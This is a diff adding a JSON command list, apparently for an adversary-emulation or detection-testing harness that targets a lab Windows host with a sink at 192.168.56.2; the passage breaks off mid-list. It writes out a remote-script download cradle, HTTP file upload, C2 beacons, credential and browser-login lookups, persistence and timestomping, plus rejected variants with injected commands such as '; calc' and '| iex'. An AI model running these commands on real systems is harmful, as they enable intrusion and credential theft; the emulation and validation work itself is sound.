@@ -1,0 +1,1191 @@
+{
+ "commands": [
+  {
+   "command": "$p = Start-Process -FilePath notepad.exe -PassThru; Start-Sleep -Seconds 2; Stop-Process -Id $p.Id -Force",
+   "launch": "powershell.exe -NoProfile -NonInteractive -Command \"$p = Start-Process -FilePath notepad.exe -PassThru; Start-Sleep -Seconds 2; Stop-Process -Id $p.Id -Force\"",
+   "ok": true,
+   "phase": "run",
+   "shell": "powershell",
+   "sink": "http://192.168.56.2:8000/sink",
+   "technique_id": "noise-notepad",
+   "why": "genuine"
+  },
+  {
+   "command": "whoami; hostname; Write-Output 'spoor-ea7e9d49'",
+   "launch": "powershell.exe -NoProfile -EncodedCommand dwBoAG8AYQBtAGkAOwAgAGgAbwBzAHQAbgBhAG0AZQA7ACAAVwByAGkAdABlAC0ATwB1AHQAcAB1AHQAIAAnAHMAcABvAG8AcgAtAGUAYQA3AGUAOQBkADQAOQAnAA==",
+   "ok": true,
+   "phase": "run",
+   "shell": "powershell_encoded",
+   "sink": "http://192.168.56.2:8000/sink",
+   "technique_id": "exec-ps-encoded",
+   "why": "genuine"
+  },
+  {
+   "command": "schtasks /query /fo LIST",
+   "launch": "cmd.exe /c schtasks /query /fo LIST",
+   "ok": true,
+   "phase": "run",
+   "shell": "cmd",
+   "sink": "http://192.168.56.2:8000/sink",
+   "technique_id": "noise-schtasks-query",
+   "why": "genuine"
+  },
+  {
+   "command": "Invoke-CimMethod -ClassName Win32_Process -MethodName Create -Arguments @{CommandLine='cmd /c whoami > NUL'}",
+   "launch": "powershell.exe -NoProfile -NonInteractive -Command \"Invoke-CimMethod -ClassName Win32_Process -MethodName Create -Arguments @{CommandLine='cmd /c whoami > NUL'}\"",
+   "ok": true,
+   "phase": "run",
+   "shell": "powershell",
+   "sink": "http://192.168.56.2:8000/sink",
+   "technique_id": "exec-cim-process",
+   "why": "genuine"
+  },
+  {
+   "command": "Get-Process | Sort-Object -Property CPU -Descending | Select-Object -First 5 -Property Name,Id,CPU",
+   "launch": "powershell.exe -NoProfile -NonInteractive -Command \"Get-Process | Sort-Object -Property CPU -Descending | Select-Object -First 5 -Property Name,Id,CPU\"",
+   "ok": true,
+   "phase": "run",
+   "shell": "powershell",
+   "sink": "http://192.168.56.2:8000/sink",
+   "technique_id": "noise-process-top",
+   "why": "genuine"
+  },
+  {
+   "command": "wevtutil gli Security",
+   "launch": "cmd.exe /c wevtutil gli Security",
+   "ok": true,
+   "phase": "run",
+   "shell": "cmd",
+   "sink": "http://192.168.56.2:8000/sink",
+   "technique_id": "evas-eventlog-query",
+   "why": "genuine"
+  },
+  {
+   "command": "Get-WinEvent -LogName System -MaxEvents 5 | Select-Object -Property TimeCreated,Id",
+   "launch": "powershell.exe -NoProfile -NonInteractive -Command \"Get-WinEvent -LogName System -MaxEvents 5 | Select-Object -Property TimeCreated,Id\"",
+   "ok": true,
+   "phase": "run",
+   "shell": "powershell",
+   "sink": "http://192.168.56.2:8000/sink",
+   "technique_id": "noise-system-events",
+   "why": "genuine"
+  },
+  {
+   "command": "nslookup microsoft.com",
+   "launch": "cmd.exe /c nslookup microsoft.com",
+   "ok": true,
+   "phase": "run",
+   "shell": "cmd",
+   "sink": "http://192.168.56.2:8000/sink",
+   "technique_id": "noise-nslookup",
+   "why": "genuine"
+  },
+  {
+   "command": "tasklist",
+   "launch": "cmd.exe /c tasklist",
+   "ok": true,
+   "phase": "run",
+   "shell": "cmd",
+   "sink": "http://192.168.56.2:8000/sink",
+   "technique_id": "noise-tasklist",
+   "why": "genuine"
+  },
+  {
+   "command": "Get-ChildItem -Path ([Environment]::GetFolderPath('MyDocuments')) -ErrorAction SilentlyContinue | Select-Object -First 10 -Property Name",
+   "launch": "powershell.exe -NoProfile -NonInteractive -Command \"Get-ChildItem -Path ([Environment]::GetFolderPath('MyDocuments')) -ErrorAction SilentlyContinue | Select-Object -First 10 -Property Name\"",
+   "ok": true,
+   "phase": "run",
+   "shell": "powershell",
+   "sink": "http://192.168.56.2:8000/sink",
+   "technique_id": "noise-list-docs",
+   "why": "genuine"
+  },
+  {
+   "command": "ipconfig",
+   "launch": "cmd.exe /c ipconfig",
+   "ok": true,
+   "phase": "run",
+   "shell": "cmd",
+   "sink": "http://192.168.56.2:8000/sink",
+   "technique_id": "noise-ipconfig",
+   "why": "genuine"
+  },
+  {
+   "command": "Get-MpPreference | Select-Object -Property DisableRealtimeMonitoring,ExclusionPath,ExclusionExtension,ExclusionProcess",
+   "launch": "powershell.exe -NoProfile -NonInteractive -Command \"Get-MpPreference | Select-Object -Property DisableRealtimeMonitoring,ExclusionPath,ExclusionExtension,ExclusionProcess\"",
+   "ok": true,
+   "phase": "run",
+   "shell": "powershell",
+   "sink": "http://192.168.56.2:8000/sink",
+   "technique_id": "evas-defender-prefs",
+   "why": "genuine"
+  },
+  {
+   "command": "ping -n 2 127.0.0.1",
+   "launch": "cmd.exe /c ping -n 2 127.0.0.1",
+   "ok": true,
+   "phase": "run",
+   "shell": "cmd",
+   "sink": "http://192.168.56.2:8000/sink",
+   "technique_id": "noise-ping",
+   "why": "genuine"
+  },
+  {
+   "command": "ipconfig /all",
+   "launch": "cmd.exe /c ipconfig /all",
+   "ok": true,
+   "phase": "run",
+   "shell": "cmd",
+   "sink": "http://192.168.56.2:8000/sink",
+   "technique_id": "disc-ipconfig",
+   "why": "genuine"
+  },
+  {
+   "command": "reg add HKCU\\Software\\Microsoft\\Windows\\CurrentVersion\\Run /v winBroker21 /t REG_SZ /d \"cmd.exe /c echo spoor-98a6416d\" /f",
+   "launch": "cmd.exe /c reg add HKCU\\Software\\Microsoft\\Windows\\CurrentVersion\\Run /v winBroker21 /t REG_SZ /d \"cmd.exe /c echo spoor-98a6416d\" /f",
+   "ok": true,
+   "phase": "run",
+   "shell": "cmd",
+   "sink": "http://192.168.56.2:8000/sink",
+   "technique_id": "pers-runkey",
+   "why": "genuine"
+  },
+  {
+   "command": "findstr /s /i /m password \"%USERPROFILE%\\Documents\\*.txt\"",
+   "launch": "cmd.exe /c findstr /s /i /m password \"%USERPROFILE%\\Documents\\*.txt\"",
+   "ok": true,
+   "phase": "run",
+   "shell": "cmd",
+   "sink": "http://192.168.56.2:8000/sink",
+   "technique_id": "cred-file-grep",
+   "why": "genuine"
+  },
+  {
+   "command": "Get-Service | Where-Object Status -eq 'Running' | Select-Object -First 10 -Property Name",
+   "launch": "powershell.exe -NoProfile -NonInteractive -Command \"Get-Service | Where-Object Status -eq 'Running' | Select-Object -First 10 -Property Name\"",
+   "ok": true,
+   "phase": "run",
+   "shell": "powershell",
+   "sink": "http://192.168.56.2:8000/sink",
+   "technique_id": "noise-services",
+   "why": "genuine"
+  },
+  {
+   "command": "Get-ChildItem -Path (Join-Path $env:LOCALAPPDATA 'Google\\Chrome\\User Data') -Filter 'Login Data*' -Recurse -ErrorAction SilentlyContinue | Select-Object -ExpandProperty FullName",
+   "launch": "powershell.exe -NoProfile -NonInteractive -Command \"Get-ChildItem -Path (Join-Path $env:LOCALAPPDATA 'Google\\Chrome\\User Data') -Filter 'Login Data*' -Recurse -ErrorAction SilentlyContinue | Select-Object -ExpandProperty FullName\"",
+   "ok": true,
+   "phase": "run",
+   "shell": "powershell",
+   "sink": "http://192.168.56.2:8000/sink",
+   "technique_id": "cred-browser-path",
+   "why": "genuine"
+  },
+  {
+   "command": "vaultcmd /list",
+   "launch": "cmd.exe /c vaultcmd /list",
+   "ok": true,
+   "phase": "run",
+   "shell": "cmd",
+   "sink": "http://192.168.56.2:8000/sink",
+   "technique_id": "cred-vaultcmd",
+   "why": "genuine"
+  },
+  {
+   "command": "dir \\\\localhost\\C$",
+   "launch": "cmd.exe /c dir \\\\localhost\\C$",
+   "ok": true,
+   "phase": "run",
+   "shell": "cmd",
+   "sink": "http://192.168.56.2:8000/sink",
+   "technique_id": "lat-admin-share",
+   "why": "genuine"
+  },
+  {
+   "command": "Test-NetConnection -ComputerName 127.0.0.1 -Port 5985 -InformationLevel Quiet",
+   "launch": "powershell.exe -NoProfile -NonInteractive -Command \"Test-NetConnection -ComputerName 127.0.0.1 -Port 5985 -InformationLevel Quiet\"",
+   "ok": true,
+   "phase": "run",
+   "shell": "powershell",
+   "sink": "http://192.168.56.2:8000/sink",
+   "technique_id": "lat-winrm-probe",
+   "why": "genuine"
+  },
+  {
+   "command": "Invoke-WebRequest -Uri 'http://192.168.56.2:8000/sink/beacon/bb42e0b2' -UserAgent 'Mozilla/4.0 (compatible; MSIE 7.0; Windows NT 6.0)' -UseBasicParsing | Out-Null",
+   "launch": "powershell.exe -NoProfile -NonInteractive -Command \"Invoke-WebRequest -Uri 'http://192.168.56.2:8000/sink/beacon/bb42e0b2' -UserAgent 'Mozilla/4.0 (compatible; MSIE 7.0; Windows NT 6.0)' -UseBasicParsing | Out-Null\"",
+   "ok": true,
+   "phase": "run",
+   "shell": "powershell",
+   "sink": "http://192.168.56.2:8000/sink",
+   "technique_id": "c2-http-beacon",
+   "why": "genuine"
+  },
+  {
+   "command": "Invoke-WebRequest -Uri 'http://192.168.56.2:8000/sink/benign' -UseBasicParsing | Out-Null",
+   "launch": "powershell.exe -NoProfile -NonInteractive -Command \"Invoke-WebRequest -Uri 'http://192.168.56.2:8000/sink/benign' -UseBasicParsing | Out-Null\"",
+   "ok": true,
+   "phase": "run",
+   "shell": "powershell",
+   "sink": "http://192.168.56.2:8000/sink",
+   "technique_id": "noise-benign-web",
+   "why": "genuine"
+  },
+  {
+   "command": "nslookup a25b59fd.c2-chromeSync83.invalid",
+   "launch": "cmd.exe /c nslookup a25b59fd.c2-chromeSync83.invalid",
+   "ok": true,
+   "phase": "run",
+   "shell": "cmd",
+   "sink": "http://192.168.56.2:8000/sink",
+   "technique_id": "c2-dns-beacon",
+   "why": "genuine"
+  },
+  {
+   "command": "reg delete HKCU\\Software\\Microsoft\\Windows\\CurrentVersion\\Run /v winBroker21 /f",
+   "launch": "cmd.exe /c reg delete HKCU\\Software\\Microsoft\\Windows\\CurrentVersion\\Run /v winBroker21 /f",
+   "ok": true,
+   "phase": "cleanup",
+   "shell": "cmd",
+   "sink": "http://192.168.56.2:8000/sink",
+   "technique_id": "pers-runkey",
+   "why": "genuine"
+  },
+  {
+   "command": "nltest /domain_trusts",
+   "launch": "cmd.exe /c nltest /domain_trusts",
+   "ok": true,
+   "phase": "run",
+   "shell": "cmd",
+   "sink": "http://192.168.56.2:8000/sink",
+   "technique_id": "disc-nltest",
+   "why": "genuine"
+  },
+  {
+   "command": "whoami /all",
+   "launch": "cmd.exe /c whoami /all",
+   "ok": true,
+   "phase": "run",
+   "shell": "cmd",
+   "sink": "http://192.168.56.2:8000/sink",
+   "technique_id": "disc-whoami-all",
+   "why": "genuine"
+  },
+  {
+   "command": "$f = Join-Path ([Environment]::GetFolderPath('Startup')) 'javaAgent46.bat'; Set-Content -Path $f -Value '@echo spoor-966baea1'",
+   "launch": "powershell.exe -NoProfile -NonInteractive -Command \"$f = Join-Path ([Environment]::GetFolderPath('Startup')) 'javaAgent46.bat'; Set-Content -Path $f -Value '@echo spoor-966baea1'\"",
+   "ok": true,
+   "phase": "run",
+   "shell": "powershell",
+   "sink": "http://192.168.56.2:8000/sink",
+   "technique_id": "pers-startup-folder",
+   "why": "genuine"
+  },
+  {
+   "command": "cmdkey /list",
+   "launch": "cmd.exe /c cmdkey /list",
+   "ok": true,
+   "phase": "run",
+   "shell": "cmd",
+   "sink": "http://192.168.56.2:8000/sink",
+   "technique_id": "cred-cmdkey",
+   "why": "genuine"
+  },
+  {
+   "command": "Remove-Item -Path (Join-Path ([Environment]::GetFolderPath('Startup')) 'javaAgent46.bat') -Force -ErrorAction SilentlyContinue",
+   "launch": "powershell.exe -NoProfile -NonInteractive -Command \"Remove-Item -Path (Join-Path ([Environment]::GetFolderPath('Startup')) 'javaAgent46.bat') -Force -ErrorAction SilentlyContinue\"",
+   "ok": true,
+   "phase": "cleanup",
+   "shell": "powershell",
+   "sink": "http://192.168.56.2:8000/sink",
+   "technique_id": "pers-startup-folder",
+   "why": "genuine"
+  },
+  {
+   "command": "powershell.exe -NoP -W Hidden -C \"IEX (New-Object Net.WebClient).DownloadString('http://192.168.56.2:8000/sink/stage/5c14bc4a.ps1')\"",
+   "launch": "cmd.exe /c powershell.exe -NoP -W Hidden -C \"IEX (New-Object Net.WebClient).DownloadString('http://192.168.56.2:8000/sink/stage/5c14bc4a.ps1')\"",
+   "ok": true,
+   "phase": "run",
+   "shell": "cmd",
+   "sink": "http://192.168.56.2:8000/sink",
+   "technique_id": "exec-ps-cradle",
+   "why": "genuine"
+  },
+  {
+   "command": "Get-Clipboard",
+   "launch": "powershell.exe -NoProfile -NonInteractive -Command \"Get-Clipboard\"",
+   "ok": true,
+   "phase": "run",
+   "shell": "powershell",
+   "sink": "http://192.168.56.2:8000/sink",
+   "technique_id": "coll-clipboard",
+   "why": "genuine"
+  },
+  {
+   "command": "$f = Join-Path $env:TEMP 'officeService27.bin'; try { $b = New-Object byte[] 4096; (New-Object Random).NextBytes($b); [IO.File]::WriteAllBytes($f, $b); Invoke-WebRequest -Uri 'http://192.168.56.2:8000/sink/up/da9c025a' -Method Post -InFile $f -ContentType 'application/octet-stream' -UseBasicParsing | Out-Null } finally { Remove-Item -Path $f -Force -ErrorAction SilentlyContinue }",
+   "launch": "powershell.exe -NoProfile -NonInteractive -Command \"$f = Join-Path $env:TEMP 'officeService27.bin'; try { $b = New-Object byte[] 4096; (New-Object Random).NextBytes($b); [IO.File]::WriteAllBytes($f, $b); Invoke-WebRequest -Uri 'http://192.168.56.2:8000/sink/up/da9c025a' -Method Post -InFile $f -ContentType 'application/octet-stream' -UseBasicParsing | Out-Null } finally { Remove-Item -Path $f -Force -ErrorAction SilentlyContinue }\"",
+   "ok": true,
+   "phase": "run",
+   "shell": "powershell",
+   "sink": "http://192.168.56.2:8000/sink",
+   "technique_id": "exfil-http-post",
+   "why": "genuine"
+  },
+  {
+   "command": "echo abe19f58 & whoami & hostname & ver",
+   "launch": "cmd.exe /c echo abe19f58 & whoami & hostname & ver",
+   "ok": true,
+   "phase": "run",
+   "shell": "cmd",
+   "sink": "http://192.168.56.2:8000/sink",
+   "technique_id": "exec-cmd-chain",
+   "why": "genuine"
+  },
+  {
+   "command": "$p = Join-Path $env:TEMP 'defenderService78.log'; Set-Content -Path $p -Value 'a5e333cb'; $old = (Get-Date).AddYears(-2); (Get-Item $p).CreationTime = $old; (Get-Item $p).LastWriteTime = $old",
+   "launch": "powershell.exe -NoProfile -NonInteractive -Command \"$p = Join-Path $env:TEMP 'defenderService78.log'; Set-Content -Path $p -Value 'a5e333cb'; $old = (Get-Date).AddYears(-2); (Get-Item $p).CreationTime = $old; (Get-Item $p).LastWriteTime = $old\"",
+   "ok": true,
+   "phase": "run",
+   "shell": "powershell",
+   "sink": "http://192.168.56.2:8000/sink",
+   "technique_id": "evas-timestomp",
+   "why": "genuine"
+  },
+  {
+   "command": "net localgroup administrators",
+   "launch": "cmd.exe /c net localgroup administrators",
+   "ok": true,
+   "phase": "run",
+   "shell": "cmd",
+   "sink": "http://192.168.56.2:8000/sink",
+   "technique_id": "disc-local-admins",
+   "why": "genuine"
+  },
+  {
+   "command": "Remove-Item -Path (Join-Path $env:TEMP 'defenderService78.log') -Force -ErrorAction SilentlyContinue",
+   "launch": "powershell.exe -NoProfile -NonInteractive -Command \"Remove-Item -Path (Join-Path $env:TEMP 'defenderService78.log') -Force -ErrorAction SilentlyContinue\"",
+   "ok": true,
+   "phase": "cleanup",
+   "shell": "powershell",
+   "sink": "http://192.168.56.2:8000/sink",
+   "technique_id": "evas-timestomp",
+   "why": "genuine"
+  },
+  {
+   "command": "schtasks /create /tn \"adobeUpdate43\" /tr \"cmd.exe /c echo spoor\" /sc onlogon /f",
+   "launch": "cmd.exe /c schtasks /create /tn \"adobeUpdate43\" /tr \"cmd.exe /c echo spoor\" /sc onlogon /f",
+   "ok": true,
+   "phase": "run",
+   "shell": "cmd",
+   "sink": "http://192.168.56.2:8000/sink",
+   "technique_id": "pers-schtask",
+   "why": "genuine"
+  },
+  {
+   "command": "$ProgressPreference = 'SilentlyContinue'; $d = Join-Path $env:TEMP 'nvidiaHost32'; New-Item -ItemType Directory -Path $d -Force | Out-Null; 1..5 | ForEach-Object { Set-Content -Path (Join-Path $d ('doc' + $_ + '.txt')) -Value ([guid]::NewGuid().ToString()) }; Compress-Archive -Path (Join-Path $d '*') -DestinationPath (Join-Path $env:TEMP 'nvidiaHost32.zip') -Force",
+   "launch": "powershell.exe -NoProfile -NonInteractive -Command \"$ProgressPreference = 'SilentlyContinue'; $d = Join-Path $env:TEMP 'nvidiaHost32'; New-Item -ItemType Directory -Path $d -Force | Out-Null; 1..5 | ForEach-Object { Set-Content -Path (Join-Path $d ('doc' + $_ + '.txt')) -Value ([guid]::NewGuid().ToString()) }; Compress-Archive -Path (Join-Path $d '*') -DestinationPath (Join-Path $env:TEMP 'nvidiaHost32.zip') -Force\"",
+   "ok": true,
+   "phase": "run",
+   "shell": "powershell",
+   "sink": "http://192.168.56.2:8000/sink",
+   "technique_id": "coll-stage-archive",
+   "why": "genuine"
+  },
+  {
+   "command": "Remove-Item -Path (Join-Path $env:TEMP 'nvidiaHost32') -Recurse -Force -ErrorAction SilentlyContinue; Remove-Item -Path (Join-Path $env:TEMP 'nvidiaHost32.zip') -Force -ErrorAction SilentlyContinue",
+   "launch": "powershell.exe -NoProfile -NonInteractive -Command \"Remove-Item -Path (Join-Path $env:TEMP 'nvidiaHost32') -Recurse -Force -ErrorAction SilentlyContinue; Remove-Item -Path (Join-Path $env:TEMP 'nvidiaHost32.zip') -Force -ErrorAction SilentlyContinue\"",
+   "ok": true,
+   "phase": "cleanup",
+   "shell": "powershell",
+   "sink": "http://192.168.56.2:8000/sink",
+   "technique_id": "coll-stage-archive",
+   "why": "genuine"
+  },
+  {
+   "command": "schtasks /delete /tn \"adobeUpdate43\" /f",
+   "launch": "cmd.exe /c schtasks /delete /tn \"adobeUpdate43\" /f",
+   "ok": true,
+   "phase": "cleanup",
+   "shell": "cmd",
+   "sink": "http://192.168.56.2:8000/sink",
+   "technique_id": "pers-schtask",
+   "why": "genuine"
+  },
+  {
+   "command": "systeminfo",
+   "launch": "cmd.exe /c systeminfo",
+   "ok": true,
+   "phase": "run",
+   "shell": "cmd",
+   "sink": "http://192.168.56.2:8000/sink",
+   "technique_id": "disc-systeminfo",
+   "why": "genuine"
+  },
+  {
+   "command": "netstat -ano",
+   "launch": "cmd.exe /c netstat -ano",
+   "ok": true,
+   "phase": "run",
+   "shell": "cmd",
+   "sink": "http://192.168.56.2:8000/sink",
+   "technique_id": "disc-netstat",
+   "why": "genuine"
+  },
+  {
+   "command": "echo 1f0916cb > \"%TEMP%\\officeMonitor10.dat\" & attrib +h \"%TEMP%\\officeMonitor10.dat\"",
+   "launch": "cmd.exe /c echo 1f0916cb > \"%TEMP%\\officeMonitor10.dat\" & attrib +h \"%TEMP%\\officeMonitor10.dat\"",
+   "ok": true,
+   "phase": "run",
+   "shell": "cmd",
+   "sink": "http://192.168.56.2:8000/sink",
+   "technique_id": "evas-hidden-file",
+   "why": "genuine"
+  },
+  {
+   "command": "attrib -h \"%TEMP%\\officeMonitor10.dat\" & del /f /q \"%TEMP%\\officeMonitor10.dat\"",
+   "launch": "cmd.exe /c attrib -h \"%TEMP%\\officeMonitor10.dat\" & del /f /q \"%TEMP%\\officeMonitor10.dat\"",
+   "ok": true,
+   "phase": "cleanup",
+   "shell": "cmd",
+   "sink": "http://192.168.56.2:8000/sink",
+   "technique_id": "evas-hidden-file",
+   "why": "genuine"
+  },
+  {
+   "command": "tasklist /svc",
+   "launch": "cmd.exe /c tasklist /svc",
+   "ok": true,
+   "phase": "run",
+   "shell": "cmd",
+   "sink": "http://192.168.56.2:8000/sink",
+   "technique_id": "disc-tasklist",
+   "why": "genuine"
+  },
+  {
+   "command": "net view",
+   "launch": "cmd.exe /c net view",
+   "ok": true,
+   "phase": "run",
+   "shell": "cmd",
+   "sink": "http://192.168.56.2:8000/sink",
+   "technique_id": "disc-net-view",
+   "why": "genuine"
+  },
+  {
+   "command": "Get-CimInstance -Namespace root/SecurityCenter2 -ClassName AntiVirusProduct | Select-Object -Property displayName,productState",
+   "launch": "powershell.exe -NoProfile -NonInteractive -Command \"Get-CimInstance -Namespace root/SecurityCenter2 -ClassName AntiVirusProduct | Select-Object -Property displayName,productState\"",
+   "ok": true,
+   "phase": "run",
+   "shell": "powershell",
+   "sink": "http://192.168.56.2:8000/sink",
+   "technique_id": "disc-av-query",
+   "why": "genuine"
+  },
+  {
+   "command": "net user",
+   "launch": "cmd.exe /c net user",
+   "ok": true,
+   "phase": "run",
+   "shell": "cmd",
+   "sink": "http://192.168.56.2:8000/sink",
+   "technique_id": "disc-net-user",
+   "why": "genuine"
+  },
+  {
+   "command": "$p = Start-Process -FilePath notepad.exe -PassThru; Start-Sleep -Seconds 2; Stop-Process -Id $p.Id -Force ; calc",
+   "ok": false,
+   "phase": "run",
+   "shell": "powershell",
+   "sink": "http://192.168.56.2:8000/sink",
+   "technique_id": "noise-notepad",
+   "why": "semicolon"
+  },
+  {
+   "command": "Get-MpPreference | Select-Object -Property DisableRealtimeMonitoring,ExclusionPath,ExclusionExtension,ExclusionProcess ; calc",
+   "ok": false,
+   "phase": "run",
+   "shell": "powershell",
+   "sink": "http://192.168.56.2:8000/sink",
+   "technique_id": "evas-defender-prefs",
+   "why": "semicolon"
+  },
+  {
+   "command": "Invoke-WebRequest -Uri 'http://192.168.56.2:8000/sink/benign' -UseBasicParsing | Out-Null ; calc",
+   "ok": false,
+   "phase": "run",
+   "shell": "powershell",
+   "sink": "http://192.168.56.2:8000/sink",
+   "technique_id": "noise-benign-web",
+   "why": "semicolon"
+  },
+  {
+   "command": "echo abe19f58 & whoami & hostname & ver ; calc",
+   "ok": false,
+   "phase": "run",
+   "shell": "cmd",
+   "sink": "http://192.168.56.2:8000/sink",
+   "technique_id": "exec-cmd-chain",
+   "why": "semicolon"
+  },
+  {
+   "command": "attrib -h \"%TEMP%\\officeMonitor10.dat\" & del /f /q \"%TEMP%\\officeMonitor10.dat\" ; calc",
+   "ok": false,
+   "phase": "cleanup",
+   "shell": "cmd",
+   "sink": "http://192.168.56.2:8000/sink",
+   "technique_id": "evas-hidden-file",
+   "why": "semicolon"
+  },
+  {
+   "command": "whoami; hostname; Write-Output 'spoor-ea7e9d49' & calc.exe",
+   "ok": false,
+   "phase": "run",
+   "shell": "powershell_encoded",
+   "sink": "http://192.168.56.2:8000/sink",
+   "technique_id": "exec-ps-encoded",
+   "why": "ampersand"
+  },
+  {
+   "command": "ping -n 2 127.0.0.1 & calc.exe",
+   "ok": false,
+   "phase": "run",
+   "shell": "cmd",
+   "sink": "http://192.168.56.2:8000/sink",
+   "technique_id": "noise-ping",
+   "why": "ampersand"
+  },
+  {
+   "command": "nslookup a25b59fd.c2-chromeSync83.invalid & calc.exe",
+   "ok": false,
+   "phase": "run",
+   "shell": "cmd",
+   "sink": "http://192.168.56.2:8000/sink",
+   "technique_id": "c2-dns-beacon",
+   "why": "ampersand"
+  },
+  {
+   "command": "$p = Join-Path $env:TEMP 'defenderService78.log'; Set-Content -Path $p -Value 'a5e333cb'; $old = (Get-Date).AddYears(-2); (Get-Item $p).CreationTime = $old; (Get-Item $p).LastWriteTime = $old & calc.exe",
+   "ok": false,
+   "phase": "run",
+   "shell": "powershell",
+   "sink": "http://192.168.56.2:8000/sink",
+   "technique_id": "evas-timestomp",
+   "why": "ampersand"
+  },
+  {
+   "command": "tasklist /svc & calc.exe",
+   "ok": false,
+   "phase": "run",
+   "shell": "cmd",
+   "sink": "http://192.168.56.2:8000/sink",
+   "technique_id": "disc-tasklist",
+   "why": "ampersand"
+  },
+  {
+   "command": "schtasks /query /fo LIST | iex",
+   "ok": false,
+   "phase": "run",
+   "shell": "cmd",
+   "sink": "http://192.168.56.2:8000/sink",
+   "technique_id": "noise-schtasks-query",
+   "why": "pipe"
+  },
+  {
+   "command": "ipconfig /all | iex",
+   "ok": false,
+   "phase": "run",
+   "shell": "cmd",
+   "sink": "http://192.168.56.2:8000/sink",
+   "technique_id": "disc-ipconfig",
+   "why": "pipe"
+  },
+  {
+   "command": "reg delete HKCU\\Software\\Microsoft\\Windows\\CurrentVersion\\Run /v winBroker21 /f | iex",
+   "ok": false,
+   "phase": "cleanup",
+   "shell": "cmd",
+   "sink": "http://192.168.56.2:8000/sink",
+   "technique_id": "pers-runkey",
+   "why": "pipe"
+  },
+  {
+   "command": "net localgroup administrators | iex",
+   "ok": false,
+   "phase": "run",
+   "shell": "cmd",
+   "sink": "http://192.168.56.2:8000/sink",
+   "technique_id": "disc-local-admins",
+   "why": "pipe"
+  },
+  {
+   "command": "net view | iex",
+   "ok": false,
+   "phase": "run",
+   "shell": "cmd",
+   "sink": "http://192.168.56.2:8000/sink",
+   "technique_id": "disc-net-view",
+   "why": "pipe"
+  },
+  {
+   "command": "Invoke-CimMethod -ClassName Win32_Process -MethodName Create -Arguments @{CommandLine='cmd /c whoami > NUL'} $(calc)",
+   "ok": false,
+   "phase": "run",
+   "shell": "powershell",
+   "sink": "http://192.168.56.2:8000/sink",
+   "technique_id": "exec-cim-process",
+   "why": "subexpression"
+  },
+  {
+   "command": "reg add HKCU\\Software\\Microsoft\\Windows\\CurrentVersion\\Run /v winBroker21 /t REG_SZ /d \"cmd.exe /c echo spoor-98a6416d\" /f $(calc)",
+   "ok": false,
+   "phase": "run",
+   "shell": "cmd",
+   "sink": "http://192.168.56.2:8000/sink",
+   "technique_id": "pers-runkey",
+   "why": "subexpression"
+  },
+  {
+   "command": "nltest /domain_trusts $(calc)",
+   "ok": false,
+   "phase": "run",
+   "shell": "cmd",
+   "sink": "http://192.168.56.2:8000/sink",
+   "technique_id": "disc-nltest",
+   "why": "subexpression"
+  },
+  {
+   "command": "Remove-Item -Path (Join-Path $env:TEMP 'defenderService78.log') -Force -ErrorAction SilentlyContinue $(calc)",
+   "ok": false,
+   "phase": "cleanup",
+   "shell": "powershell",
+   "sink": "http://192.168.56.2:8000/sink",
+   "technique_id": "evas-timestomp",
+   "why": "subexpression"
+  },
+  {
+   "command": "Get-CimInstance -Namespace root/SecurityCenter2 -ClassName AntiVirusProduct | Select-Object -Property displayName,productState $(calc)",
+   "ok": false,
+   "phase": "run",
+   "shell": "powershell",
+   "sink": "http://192.168.56.2:8000/sink",
+   "technique_id": "disc-av-query",
+   "why": "subexpression"
+  },
+  {
+   "command": "Get-Process | Sort-Object -Property CPU -Descending | Select-Object -First 5 -Property Name,Id,CPU `calc`",
+   "ok": false,
+   "phase": "run",
+   "shell": "powershell",
+   "sink": "http://192.168.56.2:8000/sink",
+   "technique_id": "noise-process-top",
+   "why": "backticks"
+  },
+  {
+   "command": "findstr /s /i /m password \"%USERPROFILE%\\Documents\\*.txt\" `calc`",
+   "ok": false,
+   "phase": "run",
+   "shell": "cmd",
+   "sink": "http://192.168.56.2:8000/sink",
+   "technique_id": "cred-file-grep",
+   "why": "backticks"
+  },
+  {
+   "command": "whoami /all `calc`",
+   "ok": false,
+   "phase": "run",
+   "shell": "cmd",
+   "sink": "http://192.168.56.2:8000/sink",
+   "technique_id": "disc-whoami-all",
+   "why": "backticks"
+  },
+  {
+   "command": "schtasks /create /tn \"adobeUpdate43\" /tr \"cmd.exe /c echo spoor\" /sc onlogon /f `calc`",
+   "ok": false,
+   "phase": "run",
+   "shell": "cmd",
+   "sink": "http://192.168.56.2:8000/sink",
+   "technique_id": "pers-schtask",
+   "why": "backticks"
+  },
+  {
+   "command": "net user `calc`",
+   "ok": false,
+   "phase": "run",
+   "shell": "cmd",
+   "sink": "http://192.168.56.2:8000/sink",
+   "technique_id": "disc-net-user",
+   "why": "backticks"
+  },
+  {
+   "command": "wevtutil gli Security -ExtraArg 1",
+   "ok": false,
+   "phase": "run",
+   "shell": "cmd",
+   "sink": "http://192.168.56.2:8000/sink",
+   "technique_id": "evas-eventlog-query",
+   "why": "extra-arg"
+  },
+  {
+   "command": "Get-Service | Where-Object Status -eq 'Running' | Select-Object -First 10 -Property Name -ExtraArg 1",
+   "ok": false,
+   "phase": "run",
+   "shell": "powershell",
+   "sink": "http://192.168.56.2:8000/sink",
+   "technique_id": "noise-services",
+   "why": "extra-arg"
+  },
+  {
+   "command": "$f = Join-Path ([Environment]::GetFolderPath('Startup')) 'javaAgent46.bat'; Set-Content -Path $f -Value '@echo spoor-966baea1' -ExtraArg 1",
+   "ok": false,
+   "phase": "run",
+   "shell": "powershell",
+   "sink": "http://192.168.56.2:8000/sink",
+   "technique_id": "pers-startup-folder",
+   "why": "extra-arg"
+  },
+  {
+   "command": "$ProgressPreference = 'SilentlyContinue'; $d = Join-Path $env:TEMP 'nvidiaHost32'; New-Item -ItemType Directory -Path $d -Force | Out-Null; 1..5 | ForEach-Object { Set-Content -Path (Join-Path $d ('doc' + $_ + '.txt')) -Value ([guid]::NewGuid().ToString()) }; Compress-Archive -Path (Join-Path $d '*') -DestinationPath (Join-Path $env:TEMP 'nvidiaHost32.zip') -Force -ExtraArg 1",
+   "ok": false,
+   "phase": "run",
+   "shell": "powershell",
+   "sink": "http://192.168.56.2:8000/sink",
+   "technique_id": "coll-stage-archive",
+   "why": "extra-arg"
+  },
+  {
+   "command": "Get-WinEvent -LogName System -MaxEvents 5 | Select-Object -Property TimeCreated,Id\ncalc.exe",
+   "ok": false,
+   "phase": "run",
+   "shell": "powershell",
+   "sink": "http://192.168.56.2:8000/sink",
+   "technique_id": "noise-system-events",
+   "why": "newline"
+  },
+  {
